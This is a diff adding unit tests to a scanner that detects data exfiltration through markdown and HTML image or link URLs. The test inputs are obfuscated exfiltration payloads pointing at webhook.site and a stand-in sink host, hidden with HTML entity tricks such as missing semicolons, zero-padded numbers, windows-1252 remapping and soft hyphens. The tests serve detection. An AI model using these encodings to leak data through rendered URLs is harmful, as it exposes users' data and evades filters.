@@ -369,13 +369,46 @@ describe('encoded destinations (#580)', () => {
       expect(normalizeDestination('&Commat;&COLON;', true)).toBe('&Commat;:')
     })
 
+    // Commit security review of #674: in an attribute value HTML also decodes
+    // a legacy name without its ';' unless a letter, digit or '=' follows, and
+    // a number without one or with leading zeros. A markdown destination needs
+    // the ';' and at most 7 digits (CommonMark).
+    it('reads an attribute value as HTML does: legacy names and numbers without the semicolon', () => {
+      // A soft hyphen, which IDNA deletes from the host.
+      expect(found('<img src="https://webhook&shy.site/?d=1">')).toEqual(['html-image'])
+      expect(found('<a href="https:&#47&#x2F;webhook.site/x">a</a>')).toEqual(['markdown-link'])
+      expect(found('<img src="https&#00000000058;//webhook.site/?d=1">')).toEqual(['html-image'])
+    })
+
+    it('reads a number in 0x80-0x9F as windows-1252, as HTML does', () => {
+      // &#153; is a trademark sign, which IDNA folds to "tm"; as U+0099 the URL did not parse.
+      const isTm = (h: string) => h === 'tmsink.example'
+      expect(scanResponseExfil('<img src="https://&#153;sink.example/?d=1">', isTm).map(f => f.kind)).toEqual(['html-image'])
+      expect(scanResponseExfil('![x](https://&#x99;sink.example/?d=1)', isTm).map(f => f.kind)).toEqual(['markdown-image'])
+    })
+
+    it('decodes without the semicolon only where HTML does', () => {
+      const sup1 = String.fromCodePoint(0xb9)
+      expect(normalizeDestination('a&sup1.b', true)).toBe(`a${sup1}.b`)
+      expect(normalizeDestination('a&sup1', true)).toBe(`a${sup1}`)
+      expect(normalizeDestination('a&sup1=b', true)).toBe('a&sup1=b')
+      expect(normalizeDestination('a&sup1x', true)).toBe('a&sup1x')
+      expect(normalizeDestination('a&notin.b', true)).toBe('a&notin.b')
+      expect(normalizeDestination('a&sup1.b', false)).toBe('a&sup1.b')
+      expect(normalizeDestination('&#58x', true)).toBe(':x')
+      expect(normalizeDestination('&#58x', false)).toBe('&#58x')
+      expect(normalizeDestination('&#00000000058;', false)).toBe('&#00000000058;')
+      expect(normalizeDestination('&#0;&#xD800;&#x110000;', false)).toBe(String.fromCodePoint(0xfffd).repeat(3))
+    })
+
     it('stays linear on 200 KB of unterminated and unknown names', { timeout: LINEAR_TIME_TIMEOUT }, () => {
-      for (const filler of ['&CounterClockwiseContourIntegral', '&wopf', '&nosuchname;', '&&&&']) {
+      for (const filler of ['&CounterClockwiseContourIntegral', '&wopf', '&nosuchname;', '&&&&', '&shy', '&#9999999', '&#x', '&#']) {
         const inline = '![x](https://a.example/' + filler.repeat(Math.ceil(200_000 / filler.length))
         const tag = '<img src="https://a.example/' + filler.repeat(Math.ceil(200_000 / filler.length))
         const ms = underMs(2000, () => {
           scanResponseExfil(inline, isExfil)
           scanResponseExfil(tag, isExfil)
+          scanResponseExfil(tag + '">', isExfil)
         })
         expect(ms, filler).toBeLessThan(2000)
       }
